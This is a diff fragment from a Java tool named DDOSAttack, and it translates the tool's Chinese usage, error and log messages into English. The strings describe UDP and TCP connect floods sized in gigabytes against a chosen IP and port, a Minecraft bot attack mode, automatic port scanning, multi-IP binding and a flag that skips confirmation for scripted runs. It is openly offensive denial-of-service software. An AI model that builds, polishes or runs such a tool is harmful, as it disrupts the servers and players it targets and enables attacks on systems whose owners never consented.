             try { cfg.packetSize = Integer.parseInt(s); }
             catch (NumberFormatException e) {
-                System.err.println("[!] --size 必须是整数，实际得到: " + s);
+                System.err.println("[!] --size must be an integer, got: " + s);
                 return false;
             }
             sizeUserSpecified = true;
@@ -1193,7 +1193,7 @@ class DDOSAttack {
         cfg.strictCheck = params.containsKey("--strict-check");
 
         if (cfg.noCheck && cfg.strictCheck) {
-            System.err.println("[!] --no-check 与 --strict-check 互斥，不能同时使用");
+            System.err.println("[!] --no-check and --strict-check are mutually exclusive");
             return false;
         }
 
@@ -1203,11 +1203,11 @@ class DDOSAttack {
             String s = params.get("--max-retries");
             try { cfg.maxRetries = Integer.parseInt(s); }
             catch (NumberFormatException e) {
-                System.err.println("[!] --max-retries 必须是整数，实际得到: " + s);
+                System.err.println("[!] --max-retries must be an integer, got: " + s);
                 return false;
             }
             if (cfg.maxRetries < 0) {
-                System.err.println("[!] max-retries 必须 >= 0");
+                System.err.println("[!] max-retries must be >= 0");
                 return false;
             }
         }
@@ -1215,11 +1215,11 @@ class DDOSAttack {
         if (cfg.useTcp) {
             if (!sizeUserSpecified) cfg.packetSize = TCP_DEFAULT_PAYLOAD;
             if (cfg.randomTargetPort) {
-                System.err.println("[!] TCP 模式下 --random-port 被忽略");
+                System.err.println("[!] --random-port ignored in TCP mode");
                 cfg.randomTargetPort = false;
             }
             if (params.containsKey("--no-vary")) {
-                System.err.println("[!] TCP 模式下 --no-vary 被忽略");
+                System.err.println("[!] --no-vary ignored in TCP mode");
             }
             cfg.varyPayload = false;
         } else {
@@ -1280,52 +1280,52 @@ class DDOSAttack {
                 }
             }
         } catch (SocketException e) {
-            System.err.println("[!] 枚举网卡失败: " + e.getMessage());
+            System.err.println("[!] Failed to enumerate interfaces: " + e.getMessage());
         }
         return result;
     }
 
     static void printUsage() {
-        System.out.println("[+] 用法: java DDOSAttack -t <IP> -p <PORT> -g <GB> [选项]");
-        System.out.println("    java DDOSAttack --minecraft            Minecraft 假人攻击模式（交互）");
-        System.out.println("    无参数或参数不完整时会自动进入 Minecraft 图形界面");
+        System.out.println("[+] Usage: java DDOSAttack -t <IP> -p <PORT> -g <GB> [options]");
+        System.out.println("    java DDOSAttack --minecraft            Minecraft bot attack mode (interactive)");
+        System.out.println("    Auto-enters Minecraft GUI when no args or incomplete args");
         System.out.println();
-        System.out.println("[+] 必填参数:");
-        System.out.println("  -t, --target        目标 IP");
-        System.out.println("  -p, --port          目标端口");
-        System.out.println("  -g, --gb            总流量 (GB)");
+        System.out.println("[+] Required arguments:");
+        System.out.println("  -t, --target        Target IP");
+        System.out.println("  -p, --port          Target port");
+        System.out.println("  -g, --gb            Total traffic (GB)");
         System.out.println();
-        System.out.println("[+] 可选参数:");
-        System.out.println("  -P, --processes     线程数（默认 4）");
-        System.out.println("  -T, --threads       同 -P（别名）");
-        System.out.println("  -b, --burst         每突发包数（默认 50）");
-        System.out.println("  -r, --rate          每突发秒数，全局速率 = burstSize/rate pps");
-        System.out.println("  -d, --duration      持续时间（秒，默认 0 = 直到发完）");
-        System.out.println("  -s, --src-port      源端口基数，-1 = 随机（默认 -1）");
-        System.out.println("  --size              载荷大小（默认 UDP 1490，TCP 64）");
-        System.out.println("  --random-port       随机目标端口（仅 UDP）");
-        System.out.println("  --bind-local        每个线程绑定不同本地 IP");
-        System.out.println("  --tcp               TCP connect 洪泛（非 SYN）");
-        System.out.println("  --vary / --no-vary  载荷变异（仅 UDP，默认开启）");
-        System.out.println("  -y, --yes           跳过交互确认（用于脚本 / CI）");
-        System.out.println("  --no-check          跳过目标端口连通性探测");
-        System.out.println("  --strict-check      探测到端口明确不可达时退出（不启动扫描/攻击）");
-        System.out.println("  --minecraft, --mc   启动 Minecraft 假人攻击模式（交互，带图形界面）");
-        System.out.println("  --log <file>        日志文件路径");
-        System.out.println("  --max-retries       每包最大重试次数（默认 3）");
-        System.out.println("  -h, --help          显示本帮助");
+        System.out.println("[+] Optional arguments:");
+        System.out.println("  -P, --processes     Threads (default 4)");
+        System.out.println("  -T, --threads       Same as -P (alias)");
+        System.out.println("  -b, --burst         Packets per burst (default 50)");
+        System.out.println("  -r, --rate          Seconds per burst, global rate = burstSize/rate pps");
+        System.out.println("  -d, --duration      Duration in seconds (default 0 = until done)");
+        System.out.println("  -s, --src-port      Source port base, -1 = random (default -1)");
+        System.out.println("  --size              Payload size (default UDP 1490, TCP 64)");
+        System.out.println("  --random-port       Random target port (UDP only)");
+        System.out.println("  --bind-local        Bind a different local IP per thread");
+        System.out.println("  --tcp               TCP connect flood (not SYN)");
+        System.out.println("  --vary / --no-vary  Payload variation (UDP only, enabled by default)");
+        System.out.println("  -y, --yes           Skip interactive confirmation (for scripts / CI)");
+        System.out.println("  --no-check          Skip target port reachability probe");
+        System.out.println("  --strict-check      Exit when port is clearly unreachable (no scan/attack)");
+        System.out.println("  --minecraft, --mc   Launch Minecraft bot attack mode (interactive, with GUI)");
+        System.out.println("  --log <file>        Log file path");
+        System.out.println("  --max-retries       Max retries per packet (default 3)");
+        System.out.println("  -h, --help          Show this help");
         System.out.println();
-        System.out.println("[+] 说明:");
-        System.out.println("  * 无参数或参数不完整 → 自动进入 Minecraft 图形界面（不报错不退出）");
-        System.out.println("  * 参数完整 → 走 UDP/TCP 洪水流程");
-        System.out.println("  * 默认对目标做一次连通性探测（TCP 1s + UDP 500ms）。");
-        System.out.println("  * 以下情况会触发端口扫描：");
-        System.out.println("    - UDP 明确 ICMP 不可达，或");
-        System.out.println("    - TCP 明确拒绝 + UDP 超时（主机在线，端口大概率关闭）");
-        System.out.println("  * 流量统计包含头部（UDP +28B，TCP +40B）。");
-        System.out.println("  * 总尝试数通过 CAS 严格封顶，永不超出目标。");
-        System.out.println("  * 当 stdin 不是 TTY 时，必须加 --yes。");
-        System.out.println("  * --minecraft 模式使用图形界面，其他模式为纯命令行。");
+        System.out.println("[+] Notes:");
+        System.out.println("  * No args or incomplete args -> auto-enter Minecraft GUI (no errors, no exit)");
+        System.out.println("  * Complete args -> run UDP/TCP flood flow");
+        System.out.println("  * By default, probes target once (TCP 1s + UDP 500ms).");
+        System.out.println("  * Port scan is triggered in these cases:");
+        System.out.println("    - UDP clearly ICMP unreachable, or");
+        System.out.println("    - TCP clearly refused + UDP timeout (host online, port likely closed)");
+        System.out.println("  * Traffic stats include headers (UDP +28B, TCP +40B).");
+        System.out.println("  * Total attempts strictly capped via CAS, never exceeds target.");
+        System.out.println("  * When stdin is not a TTY, --yes is required.");
+        System.out.println("  * --minecraft mode uses GUI, other modes are pure CLI.");
     }
 
     static void printSummary(Config cfg, Logger logger) {
@@ -1339,23 +1339,23 @@ class DDOSAttack {
                 + "  wire=" + cfg.totalWireBytes + "B"
                 + (cfg.randomTargetPort ? "  random-port" : ""));
         if (cfg.rateLimit > 0) {
-            logger.log("[+] 全局速率: "
+            logger.log("[+] Global rate: "
                     + String.format("%.0f", cfg.burstSize / cfg.rateLimit) + " pps");
         }
         if (cfg.bindLocal) {
-            logger.log("[+] 每线程绑定本地 IP（Java 无法伪造源 IP）");
+            logger.log("[+] Each thread binds a local IP (Java cannot spoof source IP)");
         }
-        logger.log("[+] 总尝试数严格上限: " + cfg.totalPackets);
+        logger.log("[+] Strict max attempts: " + cfg.totalPackets);
     }
 
     static boolean confirmAttack(Config cfg, Logger logger) {
         if (cfg.assumeYes) return true;
         if (System.console() == null) {
-            logger.err("[!] 未检测到 TTY，无法提示。非交互场景请加 -y/--yes。");
+            logger.err("[!] No TTY detected, cannot prompt. For non-interactive use, add -y/--yes.");
             return false;
         }
         try {
-            System.out.print("\n[!] 确认攻击 " + cfg.targetIP + ":" + cfg.targetPort
+            System.out.print("\n[!] Confirm attack on " + cfg.targetIP + ":" + cfg.targetPort
                     + " (yes/no): ");
             System.out.flush();
             BufferedReader reader = new BufferedReader(new InputStreamReader(System.in));
@@ -1381,7 +1381,7 @@ class DDOSAttack {
                     udpWorker(threadId, quota, cfg, stats, limiter,
                               portAddresses, localAddresses, logger)));
         }
-        logger.log("[+] 开始攻击，Ctrl+C 停止");
+        logger.log("[+] Attack started, Ctrl+C to stop");
         monitorProgress(cfg, stats, futures, executor, logger);
     }
 
@@ -1469,7 +1469,7 @@ class DDOSAttack {
                                 try {
                                     channel = openUdpChannel(bindAddr, bindPort, tag, stats);
                                 } catch (IOException e) {
-                                    stats.recordError("io", tag, "重开失败: " + e.getMessage());
+                                    stats.recordError("io", tag, "reopen failed: " + e.getMessage());
                                     break;
                                 }
                             }
@@ -1521,7 +1521,7 @@ class DDOSAttack {
             futures.add(executor.submit(() ->
                     tcpWorker(threadId, quota, cfg, stats, limiter, localAddresses, logger)));
         }
-        logger.log("[+] 开始攻击，Ctrl+C 停止");
+        logger.log("[+] Attack started, Ctrl+C to stop");
         monitorProgress(cfg, stats, futures, executor, logger);
     }
 
@@ -1660,21 +1660,21 @@ class DDOSAttack {
         double rate = elapsed > 0 ? sent / (elapsed / 1000.0) : 0;
 
         logger.log("");
-        logger.log("[=] 完成:");
-        logger.log("    发送包数:     " + sent);
-        logger.log("    丢弃包数:     " + dropped);
-        logger.log("    总尝试数:     " + attempts + " / " + cfg.totalPackets);
-        logger.log("    总数据量:     " + String.format("%.4f", gb) + " GB");
-        logger.log("    耗时:         " + String.format("%.2f", elapsed / 1000.0) + "s");
-        logger.log("    平均速率:     " + String.format("%.1f", rate) + " pps");
-        logger.log("    错误:         bind=" + stats.errBind.longValue()
+        logger.log("[=] Done:");
+        logger.log("    Packets sent:     " + sent);
+        logger.log("    Packets dropped:  " + dropped);
+        logger.log("    Total attempts:   " + attempts + " / " + cfg.totalPackets);
+        logger.log("    Total data:       " + String.format("%.4f", gb) + " GB");
+        logger.log("    Elapsed:          " + String.format("%.2f", elapsed / 1000.0) + "s");
+        logger.log("    Average rate:     " + String.format("%.1f", rate) + " pps");
+        logger.log("    Errors:           bind=" + stats.errBind.longValue()
                 + " port-unreach=" + stats.errPortUnreach.longValue()
                 + " io=" + stats.errIO.longValue()
                 + " other=" + stats.errOther.longValue()
-                + " (日志抑制=" + stats.errorLimiter.suppressed() + ")");
+                + " (log suppressed=" + stats.errorLimiter.suppressed() + ")");
         List<String> errs = stats.snapshotErrors();
         if (!errs.isEmpty()) {
-            logger.log("    最近错误:");
+            logger.log("    Recent errors:");
             for (String e : errs) logger.log("      " + e);
         }
     }
